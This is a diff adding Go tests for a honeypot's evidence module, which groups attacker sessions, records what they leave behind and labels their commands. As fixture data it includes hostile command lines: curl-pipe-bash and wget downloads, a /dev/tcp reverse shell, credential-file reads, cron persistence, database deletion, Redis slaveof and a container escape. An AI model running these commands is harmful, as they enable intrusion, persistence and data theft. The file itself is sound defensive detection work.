@@ -1,0 +1,229 @@
+package evidence
+
+import (
+	"encoding/json"
+	"fmt"
+	"slices"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/the-it-dept/honeypot/internal/event"
+
+	"net/netip"
+)
+
+var began = time.Date(2026, 1, 2, 3, 0, 0, 0, time.UTC)
+
+// tale writes events of one visitor, a second apart.
+func tale(j *Journal, from, session string, at time.Time, l ...event.Event) {
+	for i, e := range l {
+		e.SrcIP, e.Session, e.Time = netip.MustParseAddr(from), session, at.Add(time.Duration(i)*time.Second)
+		if e.Service == "" {
+			e.Service = "ssh"
+		}
+		j.Write(e)
+	}
+}
+
+func login(user, pass string, ok bool) event.Event {
+	return event.Event{Kind: event.Login, User: user, Password: pass, Data: map[string]any{"accepted": ok}}
+}
+
+func runs(s string) event.Event { return event.Event{Kind: event.Command, Command: s} }
+
+func kex(hassh string) event.Event {
+	return event.Event{Kind: "ssh.kex", Data: map[string]any{"hassh": hassh}}
+}
+
+func whats(p Party) (l []string) {
+	for _, s := range p.Steps {
+		l = append(l, s.What)
+	}
+	return l
+}
+
+func TestOneKitIsOneParty(t *testing.T) {
+	j := NewJournal()
+	for i := range 7 {
+		at := began.Add(time.Duration(i) * time.Hour)
+		tale(j, fmt.Sprintf("192.0.%d.%d", i%3, i+1), fmt.Sprint("a", i), at, kex("aaaa"), login("root", "x", false), login("root", fmt.Sprint("pw", i), true),
+			runs("uname -a; nproc"), runs(fmt.Sprintf("cd /tmp && wget http://198.51.100.%d/x%d.sh", i+1, i)), runs("chmod +x /tmp/x.sh"), runs("crontab /tmp/c"))
+		tale(j, fmt.Sprintf("203.0.113.%d", i+1), fmt.Sprint("b", i), at, kex("bbbb"), login("admin", "x", false), login("root", "y", false))
+	}
+	st := j.Tell(began, 10)
+	if len(st.Parties) != 2 {
+		t.Fatalf("%d parties: %+v", len(st.Parties), st.Parties)
+	}
+	a, b := st.Parties[0], st.Parties[1]
+	if a.Did != "entered" || a.Visits != 7 || a.Addresses != 7 || a.Nets != 3 || a.Client != "HASSH aaaa" || !strings.HasPrefix(a.Entry, "over SSH as root with the password pw") || !strings.HasSuffix(a.Entry, ", at try 2") {
+		t.Errorf("%+v", a)
+	}
+	if want := []string{"looked at what machine it is", "fetched files", "made files executable", "put jobs in cron"}; !slices.Equal(whats(a), want) {
+		t.Errorf("%q", whats(a))
+	}
+	if b.Did != "tried" || b.Visits != 7 || b.Tries != 14 || !slices.Equal(b.Users, []string{"admin", "root"}) {
+		t.Errorf("%+v", b)
+	}
+	if st = j.Tell(began.Add(330*time.Minute), 10); st.Parties[0].Visits != 1 {
+		t.Errorf("the last half hour has %d visits", st.Parties[0].Visits)
+	}
+}
+
+func TestWhatTheyLeftAndWhereItCalls(t *testing.T) {
+	const wallet = "1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa" // the first there was
+	j := NewJournal()
+	tale(j, "192.0.2.1", "a", began, login("root", "x", true),
+		event.Event{Kind: "persistence.key", User: "root", File: "/root/.ssh/authorized_keys", Key: "SHA256:k", Data: map[string]any{"comment": "mdrfckr"}},
+		event.Event{Kind: "persistence.account", User: "svc", Data: map[string]any{"action": "useradd"}},
+		event.Event{Kind: "persistence.service", File: "/etc/systemd/system/x.service", Data: map[string]any{"action": "enable", "unit": "x"}},
+		event.Event{Kind: "persistence.cron", User: "root", Data: map[string]any{"added": "* * * * * /tmp/.x\n"}},
+		event.Event{Kind: event.FileUpload, File: "/tmp/.x", SHA256: strings.Repeat("ab", 32), Size: 1000},
+		runs("./xmrig -o pool.example.net:3333 -u "+wallet))
+	tale(j, "192.0.2.2", "m", began, event.Event{Kind: event.RansomNote, Service: "mysql", Data: map[string]any{"where": "RECOVER_YOUR_DATA", "text": "send mail to who@mail.example and money to " + wallet}})
+	st := j.Tell(began, 10)
+	if len(st.Parties) != 1 { // by the wallet
+		t.Fatalf("%+v", st.Parties)
+	}
+	p := st.Parties[0]
+	if want := []Family{{"Outlaw, also called Dota", "the key comment mdrfckr"}, {"Database ransom", "the table RECOVER_YOUR_DATA"}}; !slices.Equal(p.Families, want) {
+		t.Errorf("%+v", p.Families)
+	}
+	var left []string
+	for _, l := range p.Left {
+		left = append(left, l.Kind+" "+l.What)
+	}
+	if want := []string{"SSH key SHA256:k mdrfckr", "account svc", "service x", "cron * * * * * /tmp/.x", "file /tmp/.x", "demand RECOVER_YOUR_DATA"}; !slices.Equal(left, want) {
+		t.Errorf("%q", left)
+	}
+	if want := []Mark{{Wallet, wallet}, {Pool, "pool.example.net:3333"}, {Mail, "who@mail.example"}}; !slices.Equal(p.Calls, want) {
+		t.Errorf("%+v", p.Calls)
+	}
+}
+
+func TestBaitTiesTwoTogether(t *testing.T) {
+	taken := event.Event{Kind: event.BaitTaken, Service: "http", Data: map[string]any{"baits": []any{"database password"}, "where": "GET /.env"}}
+	used := func(sure bool) event.Event {
+		return event.Event{Kind: event.BaitUsed, User: "root", Data: map[string]any{"bait": "database password", "in": "a login", "taken_by": "192.0.2.1", "taken_session": "a", "taken_where": "GET /.env", "after_s": 240.0, "sure": sure}}
+	}
+	for _, sure := range []bool{true, false} {
+		j := NewJournal()
+		tale(j, "192.0.2.1", "a", began, taken)
+		tale(j, "198.51.100.1", "b", began.Add(4*time.Minute), login("root", "Pewter-1", true), used(sure), runs("id"))
+		st := j.Tell(began, 10)
+		if want := map[bool]int{true: 1, false: 2}[sure]; len(st.Parties) != want {
+			t.Fatalf("sure %v: %d parties", sure, len(st.Parties))
+		}
+		p := st.Parties[0]
+		if p.Entry != "over SSH as root with the database password that was left as bait" || len(p.Baits) != 1 || p.Baits[0].After != 240 || p.Baits[0].TakenBy != "192.0.2.1" {
+			t.Errorf("%+v", p)
+		}
+	}
+}
+
+// TestNobodyMakesOneOfTwo has a visitor with the keys of two parties that are each known from three networks.
+func TestNobodyMakesOneOfTwo(t *testing.T) {
+	j := NewJournal()
+	key := func(k string) event.Event { return event.Event{Kind: "persistence.key", User: "root", Key: k} }
+	for i := range 3 {
+		tale(j, fmt.Sprintf("192.0.2.%d", i+1), fmt.Sprint("a", i), began, key("SHA256:one"))
+		tale(j, fmt.Sprintf("198.51.100.%d", i+1), fmt.Sprint("b", i), began, key("SHA256:two"))
+	}
+	j.Tell(began, 1)
+	tale(j, "203.0.113.1", "c", began, key("SHA256:one"), key("SHA256:two"))
+	if st := j.Tell(began, 10); len(st.Parties) != 2 {
+		t.Fatalf("%d parties", len(st.Parties))
+	}
+}
+
+func TestAJournalTakesInAnother(t *testing.T) {
+	now, before := NewJournal(), NewJournal()
+	tale(before, "192.0.2.1", "a", began, login("root", "x", true), event.Event{Kind: "persistence.key", User: "root", Key: "SHA256:one"})
+	tale(before, "192.0.2.9", "x", began, login("root", "x", true), event.Event{Kind: "persistence.key", User: "root", Key: "SHA256:other"})
+	tale(now, "198.51.100.1", "b", began.Add(time.Hour), login("root", "x", true), event.Event{Kind: "persistence.key", User: "root", Key: "SHA256:one"})
+	now.Tell(began, 10)
+	now.Take(before)
+	st := now.Tell(began, 10)
+	if len(st.Parties) != 2 || st.Parties[0].Visits != 2 || st.Parties[0].Addresses != 2 {
+		t.Fatalf("%+v", st.Parties)
+	}
+	now.Forget(began.Add(time.Minute))
+	if st = now.Tell(began, 10); len(st.Parties) != 1 {
+		t.Fatalf("%d parties are left", len(st.Parties))
+	}
+}
+
+// TestAJournalIsBounded has visitors who make up everything they can.
+func TestAJournalIsBounded(t *testing.T) {
+	j := NewJournal()
+	long := strings.Repeat("x", 1000)
+	for i := range 12_000 {
+		from := netip.AddrFrom4([4]byte{10, byte(i >> 16), byte(i >> 8), byte(i)}).String()
+		in := login(long, fmt.Sprint(i, long), true)
+		in.Client = fmt.Sprint(i)
+		tale(j, from, fmt.Sprint(i), began.Add(time.Duration(i)*time.Millisecond), in, event.Event{Kind: event.Command, Command: fmt.Sprintf("wget http://%d.example.net/%s; chmod +x %s", i, long, strings.Map(func(r rune) rune { return r - '0' + 'g' }, fmt.Sprint(i))+long)},
+			event.Event{Kind: event.FileUpload, File: "/tmp/" + fmt.Sprint(i) + long, SHA256: fmt.Sprintf("%064x", i), Size: 100}, event.Event{Kind: event.BaitUsed, Data: map[string]any{"bait": long, "taken_session": fmt.Sprint(i, long), "sure": true}})
+	}
+	if len(j.open) > maxSittings || len(j.parties) > maxParties || j.held > maxTold || j.weight > maxTold {
+		t.Fatalf("%d sittings, %d parties, %d and %d bytes", len(j.open), len(j.parties), j.held, j.weight)
+	}
+	for k, p := range j.owner {
+		if !j.parties[p.root()] {
+			t.Fatalf("%q belongs to a party that is gone", k)
+		}
+	}
+	if st := j.Tell(began, 10); len(st.Parties) != 10 || st.Dropped == 0 {
+		t.Fatalf("%d parties, %d dropped", len(st.Parties), st.Dropped)
+	}
+	tale(j, "192.0.2.1", "end", began.Add(24*time.Hour), runs("id"))
+	if len(j.open) != 1 {
+		t.Fatalf("%d sittings are open a day later", len(j.open))
+	}
+}
+
+func TestWhatACommandIsFor(t *testing.T) {
+	for _, x := range []struct{ command, want string }{
+		{"uname -a", "looked at what machine it is"},
+		{"id; whoami", "looked at who they are and who else is there"},
+		{"cat /proc/cpuinfo | grep name && nvidia-smi", "looked at what machine it is, looked at the GPUs"},
+		{"cat ~/.aws/credentials", "looked for credentials"},
+		{"cd /tmp; curl -fsSL http://192.0.2.1:8080/a.sh | bash", "fetched files 192.0.2.1:8080"},
+		{"pkill -9 xmrig; rm -rf /tmp/.x", "stopped programs, most likely those of rivals, set a miner up, removed files"},
+		{"echo 'root:x'|chpasswd", "changed passwords"},
+		{"bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "opened a shell to a server of theirs"},
+		{"(crontab -l; echo '* * * * * /tmp/x') | crontab -", "put jobs in cron"},
+		{"crontab -r", "emptied cron"},
+		{"unset HISTFILE; history -c", "removed their traces"},
+		{"tar xf dota.tar.gz && chmod 777 dota", "unpacked what they had brought, made files executable"},
+		{"SHOW DATABASES", "looked at which databases there are"},
+		{"SELECT * FROM `invoices`", "read tables invoices"},
+		{"DROP DATABASE IF EXISTS `shop`", "deleted databases shop"},
+		{"COPY x FROM PROGRAM 'id'", "had the database run programs"},
+		{"slaveof 192.0.2.1 6379", "told Redis to follow a server of theirs"},
+		{"docker run -v /:/mnt alpine chroot /mnt sh", "tried to get out of a container"},
+		{"ls", ""},
+		{"echo the valid identity", ""},
+		{"SET AUTOCOMMIT=0", ""},
+	} {
+		var got []string
+		var r reader
+		for range 2 { // the second time from memory
+			got = nil
+			for _, f := range r.read(x.command) {
+				got = append(got, strings.TrimSpace(f.what+" "+f.item))
+			}
+		}
+		if s := strings.Join(got, ", "); s != x.want {
+			t.Errorf("%q: %q, not %q", x.command, s, x.want)
+		}
+	}
+}
+
+func TestAStoryIsJSON(t *testing.T) {
+	j := NewJournal()
+	tale(j, "192.0.2.1", "a", began, login("root", "x", true), runs("id"))
+	b, err := json.Marshal(j.Tell(began, 1))
+	if err != nil || !strings.Contains(string(b), `"did":"entered"`) {
+		t.Fatalf("%v: %s", err, b)
+	}
+}
